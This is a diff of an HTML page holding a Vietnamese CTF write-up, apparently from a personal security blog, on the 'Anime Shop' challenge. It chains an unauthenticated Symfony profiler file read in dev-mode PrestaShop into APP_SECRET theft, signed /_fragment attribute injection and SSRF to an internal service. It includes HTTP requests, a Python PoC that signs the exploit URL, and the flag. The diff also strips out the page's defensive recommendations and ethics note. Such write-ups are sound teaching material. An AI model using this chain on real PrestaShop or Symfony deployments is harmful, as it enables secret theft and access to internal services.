@@ -5,74 +5,121 @@
   <meta name="viewport" content="width=device-width,initial-scale=1">
   <meta name="theme-color" content="#090b0b">
   <title>Anime Shop | Hoang Ngoc Lam</title>
-  <meta name="description" content="PrestaShop dev mode làm lộ Symfony profiler, APP_SECRET và mở đường cho signed fragment SSRF vào dịch vụ nội bộ.">
+  <meta name="description" content="Source-tree PrestaShop để lộ profiler, APP_SECRET và signed fragment SSRF; PoC phản chiếu flag từ Docker internal service.">
   <link rel="stylesheet" href="../../../static/css/writeup.css">
 </head>
 <body>
   <div class="noise" aria-hidden="true"></div>
   <header class="article-header">
     <a class="brand" href="../../../">HL<span>//</span>SEC</a>
-    <a class="back-link" href="../../../#writeups">← Tất cả writeup</a>
+    <a class="back-link" href="../../../events/">← Danh mục cuộc thi</a>
   </header>
   <main>
     <section class="article-hero">
       <div class="article-kicker"><span>V1T CTF 2026</span><span>Web</span></div>
       <h1>Anime Shop</h1>
-      <p class="article-summary">PrestaShop dev mode làm lộ Symfony profiler, APP_SECRET và mở đường cho signed fragment SSRF vào dịch vụ nội bộ.</p>
+      <p class="article-summary">Source-tree PrestaShop để lộ profiler, APP_SECRET và signed fragment SSRF; PoC phản chiếu flag từ Docker internal service.</p>
       <div class="article-meta">
         <span>2026-06-28</span>
-        <span>8 phút</span>
         <span>Hard</span>
-        <span>Tài liệu nhóm</span>
       </div>
       <div class="skill-tags"><span>Symfony profiler</span><span>File read</span><span>APP_SECRET</span><span>SSRF</span></div>
     </section>
-    <div class="source-note"><strong>Ghi nhận tác giả gốc:</strong> tungdlm99. Đây là tài liệu nhóm được biên tập lại bằng tiếng Việt; hồ sơ không nhận quyền tác giả thay cho nguồn gốc.</div>
     <div class="article-layout">
-      <article class="writeup-body"><blockquote>
-<p><strong>Ghi nhận nguồn:</strong> bài gốc trong kho tư liệu mang tác giả <code>tungdlm99</code>. Bản tiếng Việt này là phần biên tập tóm lược để lưu trữ kiến thức của đội, không thay đổi quyền tác giả.</p>
-</blockquote>
-<h2 id="pham-vi-va-muc-tieu">Phạm vi và mục tiêu</h2>
-<p>Challenge triển khai PrestaShop 9.1.4 trực tiếp từ cây mã nguồn GitHub thay vì gói release đã được harden. Sai lệch vận hành này khiến development mode vẫn bật và mở ra các bề mặt debug không nên xuất hiện trên production.</p>
-<h2 id="tom-tat-chuoi-khai-thac">Tóm tắt chuỗi khai thác</h2>
+      <article class="writeup-body"><h2 id="tom-tat-exploit-chain">Tóm tắt exploit chain</h2>
+<p>Challenge chạy PrestaShop 9.1.4 từ source tree thay vì gói release. Điều này để lại development mode, Symfony Web Profiler và endpoint fragment hoạt động trên ứng dụng public. Chuỗi khai thác hoàn chỉnh là:</p>
 <pre><code class="language-text">Source-tree deployment
-  → Symfony Web Profiler không cần xác thực
-  → arbitrary file read
-  → lộ APP_SECRET
-  → ký request /_fragment hợp lệ
-  → SSRF tới dịch vụ Docker nội bộ
-  → exception page phản hồi dữ liệu nội bộ
+  -&gt; _PS_MODE_DEV_ = true
+  -&gt; Web Profiler public
+  -&gt; đọc app/config/parameters.php
+  -&gt; lấy APP_SECRET
+  -&gt; ký request /_fragment
+  -&gt; chèn request attributes để qua hai lớp bảo vệ admin
+  -&gt; Tools::file_get_contents() SSRF vào internal:5000/admin
+  -&gt; dev exception phản chiếu response body
 </code></pre>
-<h2 id="phan-tich-ky-thuat">Phân tích kỹ thuật</h2>
-<p>Tín hiệu quan trọng nhất nằm ngay trong hint về <strong>VCS</strong>. Thay vì fuzz endpoint ngẫu nhiên, hướng điều tra hợp lý là so sánh cấu hình giữa source tree và release package. Khi <code>_PS_MODE_DEV_</code> bật, Symfony profiler cung cấp đủ thông tin để đọc file cấu hình và lấy <code>APP_SECRET</code>.</p>
-<p>Có secret chưa đồng nghĩa đã có flag. Bước quyết định là hiểu cơ chế <code>UriSigner</code>: request tới <code>/_fragment</code> cần HMAC đúng, sau đó dữ liệu <code>_path</code> có thể điều khiển controller và tham số được gọi. Server công khai trở thành một SSRF proxy tới <code>http://internal:5000/admin</code>; giá trị trả về được phản chiếu qua trang lỗi dev.</p>
-<h2 id="tac-dong">Tác động</h2>
-<ul>
-<li>Lộ secret dùng để bảo vệ request nội bộ.</li>
-<li>Vượt qua trust boundary giữa frontend công khai và Docker network.</li>
-<li>Đọc dữ liệu chỉ dành cho service nội bộ.</li>
-</ul>
-<h2 id="khuyen-nghi-phong-thu">Khuyến nghị phòng thủ</h2>
-<ul>
-<li>Deploy từ artifact release đã được kiểm soát, không từ working tree.</li>
-<li>Tắt debug/profiler trên production và chặn route nội bộ ở reverse proxy.</li>
-<li>Tách secret theo mục đích, xoay vòng khi có dấu hiệu lộ.</li>
-<li>Không cho controller nhận target URL hoặc request attributes từ input không tin cậy.</li>
-</ul>
-<h2 id="bai-hoc">Bài học</h2>
-<p>Một chi tiết vận hành nhỏ có thể thay đổi toàn bộ threat model. Recon tốt bắt đầu bằng giả thuyết có thể kiểm chứng, sau đó mới ghép primitive thành attack chain.</p>
+<h2 id="be-mat-tan-cong-tu-source">Bề mặt tấn công từ source</h2>
+<p>File compose xác nhận bốn service: <code>app</code> (PrestaShop), <code>db</code>, <code>bot</code> và <code>internal</code>. Chỉ <code>app</code> được public; flag nằm tại endpoint Docker nội bộ <code><a href="http://internal:5000/admin">http://internal:5000/admin</a></code>.</p>
+<pre><code class="language-js">if (url.pathname === &quot;/admin&quot;) {
+  writeRaw(res, 200, process.env.FLAG || &quot;v1t{dummy_dummy}&quot;);
+}
+</code></pre>
+<p>Vì <code>internal</code> không public, hướng XSS qua report bot không đủ để đọc response do browser bị CORS chặn. Primitive cuối phải chạy server-side từ service <code>app</code>.</p>
+<h2 id="1-xac-nhan-profiler-khong-yeu-cau-dang-nhap">1. Xác nhận profiler không yêu cầu đăng nhập</h2>
+<p>PrestaShop mount admin dưới <code>/admin-dev</code>. Request tới trang login trả header debug token:</p>
+<pre><code class="language-http">GET /admin-dev/login HTTP/1.1
+Host: target
+
+HTTP/1.1 200 OK
+X-Debug-Token-Link: /admin-dev/_profiler/&lt;token&gt;
+</code></pre>
+<p>Mở đường dẫn profiler tương ứng trả <code>200</code> khi chưa đăng nhập. Đây là bằng chứng development mode còn bật, không chỉ là suy luận từ hint.</p>
+<h2 id="2-file-read-qua-profiler-open-action">2. File read qua Profiler open action</h2>
+<p>Profiler có action mở source cho developer. Path traversal bị chặn, nhưng <code>app/config/parameters.php</code> là file hợp lệ trong project nên vẫn đọc được:</p>
+<pre><code class="language-http">GET /admin-dev/_profiler/open?file=app/config/parameters.php&amp;line=1 HTTP/1.1
+Host: target
+</code></pre>
+<p>Response là HTML highlight source. Sau khi bỏ markup, tham số <code>secret</code> chính là Symfony <code>APP_SECRET</code>. Giá trị này không đưa vào repository; nó chỉ được dùng để tạo HMAC cho request ở bước sau.</p>
+<h2 id="3-tu-appsecret-toi-signed-fragment">3. Từ APP_SECRET tới signed fragment</h2>
+<p>Symfony chỉ cho <code>/_fragment</code> gọi controller khi query có <code>_hash</code> hợp lệ. <code>UriSigner</code> tạo chữ ký HMAC-SHA256 từ toàn bộ URI mà origin nhận được.</p>
+<p>Điểm quan trọng là tham số <code>_path</code> được <code>parse_str()</code> rồi merge vào request attributes. Vì thế nó không chỉ chọn controller mà còn cho phép đặt các attribute ảnh hưởng đến access control:</p>
+<pre><code class="language-text">_controller=Tools::file_get_contents
+url=http://internal:5000/admin
+_anonymous_controller=1
+_route=_x
+</code></pre>
+<p>Hai attribute cuối xử lý hai hàng rào riêng:</p>
+<ol>
+<li>Firewall dùng so sánh lỏng. Chuỗi <code>"1"</code> từ <code>parse_str()</code> thỏa điều kiện <code>"1" == true</code> của <code>_anonymous_controller</code>.</li>
+<li><code>TokenizedUrlsListener</code> bỏ qua kiểm tra CSRF khi route bắt đầu bằng <code>_</code>; <code>_route=_x</code> kích hoạt nhánh này.</li>
+</ol>
+<h2 id="4-ssrf-va-kenh-exfiltration">4. SSRF và kênh exfiltration</h2>
+<p><code>Tools::file_get_contents</code> nhận attribute <code>url</code> theo tên tham số, nên controller sẽ fetch <code><a href="http://internal:5000/admin">http://internal:5000/admin</a></code> từ Docker network. Hàm trả về string, không phải Symfony Response.</p>
+<p>Production thường chỉ trả lỗi 500 chung chung. Ở dev mode, <code>ControllerDoesNotReturnResponseException</code> hiển thị cả string mà controller trả về:</p>
+<pre><code class="language-text">The controller must return a Response object but it returned
+a string (&quot;v1t{...}&quot;).
+</code></pre>
+<p>Do đó trang exception vừa là dấu hiệu SSRF, vừa là kênh trả nội dung service nội bộ về client.</p>
+<h2 id="5-poc-toi-gian">5. PoC tối giản</h2>
+<p>URI phải được ký với scheme <code>http://</code> mà origin thấy, dù client có thể kết nối qua HTTPS phía ngoài proxy.</p>
+<p>Tệp PoC đã loại bỏ secret và cookie phiên: <a href="../../../static/img/v1t/anime-shop/assets/anime-shop-solver.py">anime-shop-solver.py</a>.</p>
+<pre><code class="language-python">import base64, hashlib, hmac
+from urllib.parse import quote, quote_plus, urlencode
+
+host = &quot;target&quot;
+path = &quot;/admin-dev/_fragment&quot;
+secret = &quot;&lt;APP_SECRET đọc từ profiler&gt;&quot;
+
+attrs = {
+    &quot;_controller&quot;: &quot;Tools::file_get_contents&quot;,
+    &quot;url&quot;: &quot;http://internal:5000/admin&quot;,
+    &quot;_anonymous_controller&quot;: &quot;1&quot;,
+    &quot;_route&quot;: &quot;_x&quot;,
+}
+query = &quot;?_path=&quot; + quote_plus(urlencode(attrs))
+sign_base = f&quot;http://{host}{path}{query}&quot;
+signature = base64.b64encode(
+    hmac.new(secret.encode(), sign_base.encode(), hashlib.sha256).digest()
+)
+url = f&quot;https://{host}{path}{query}&amp;_hash={quote(signature)}&quot;
+print(url)
+</code></pre>
+<p>Khi request được gửi với cookie anti-bot hợp lệ, status <code>500</code> là kết quả mong đợi: body của response chứa string do service nội bộ trả về.</p>
+<h2 id="ket-qua-xac-thuc">Kết quả xác thực</h2>
+<pre><code class="language-text">$ python3 solve.py
+FLAG: v1t{twinky_winky_tini_tiny_duck}
+</code></pre>
+<h2 id="flag">Flag</h2>
+<pre><code class="language-text">v1t{twinky_winky_tini_tiny_duck}
+</code></pre>
 </article>
       <nav class="article-toc" aria-label="Mục lục">
     <p class="toc-eyebrow">Mục lục bài viết</p>
     <ol>
-      <li class="toc-level-2"><a href="#pham-vi-va-muc-tieu">Phạm vi và mục tiêu</a></li><li class="toc-level-2"><a href="#tom-tat-chuoi-khai-thac">Tóm tắt chuỗi khai thác</a></li><li class="toc-level-2"><a href="#phan-tich-ky-thuat">Phân tích kỹ thuật</a></li><li class="toc-level-2"><a href="#tac-dong">Tác động</a></li><li class="toc-level-2"><a href="#khuyen-nghi-phong-thu">Khuyến nghị phòng thủ</a></li><li class="toc-level-2"><a href="#bai-hoc">Bài học</a></li>
+      <li class="toc-level-2"><a href="#tom-tat-exploit-chain">Tóm tắt exploit chain</a></li><li class="toc-level-2"><a href="#be-mat-tan-cong-tu-source">Bề mặt tấn công từ source</a></li><li class="toc-level-2"><a href="#1-xac-nhan-profiler-khong-yeu-cau-dang-nhap">1. Xác nhận profiler không yêu cầu đăng nhập</a></li><li class="toc-level-2"><a href="#2-file-read-qua-profiler-open-action">2. File read qua Profiler open action</a></li><li class="toc-level-2"><a href="#3-tu-appsecret-toi-signed-fragment">3. Từ APP_SECRET tới signed fragment</a></li><li class="toc-level-2"><a href="#4-ssrf-va-kenh-exfiltration">4. SSRF và kênh exfiltration</a></li><li class="toc-level-2"><a href="#5-poc-toi-gian">5. PoC tối giản</a></li><li class="toc-level-2"><a href="#ket-qua-xac-thuc">Kết quả xác thực</a></li><li class="toc-level-2"><a href="#flag">Flag</a></li>
     </ol>
   </nav>
     </div>
-    <aside class="scope-note">
-      <strong>Phạm vi đạo đức.</strong>
-      Nội dung mô tả kỹ thuật trong môi trường CTF/lab được cấp quyền. Không áp dụng lên hệ thống thực khi chưa có sự cho phép rõ ràng.
-    </aside>
   </main>
   <footer>
     <p>Hoang Ngoc Lam · Web Application Security · Offensive Security</p>
